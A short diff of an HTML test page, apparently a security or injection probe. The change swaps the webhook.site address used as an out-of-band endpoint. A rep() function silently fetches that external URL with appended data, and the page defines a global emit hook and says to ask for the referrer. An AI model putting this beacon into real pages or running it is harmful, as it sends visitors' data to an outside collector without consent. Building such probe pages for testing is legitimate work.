@@ -2,7 +2,7 @@
 <body style="font:22px sans-serif;padding:28px;background:#101820;color:#e8f">
 <h1 id="s">ostium test page 2</h1><p id="p">hook emit, ask for the referrer</p>
 <script>
-var OOB='https://webhook.site/ccc51254-47e0-48de-ab1e-02dd7f2e5c30?';
+var OOB='https://webhook.site/7e71c78d-303a-47ed-8b1c-d1062d78b27d?';
 function rep(q){try{fetch(OOB+q,{mode:'no-cors'})}catch(e){}}
 window.__emits=[];window.emit=function(s){window.__emits.push(String(s));try{document.getElementById('p').textContent=String(s).slice(0,200)}catch(e){}};
 window.pendingEvents='';
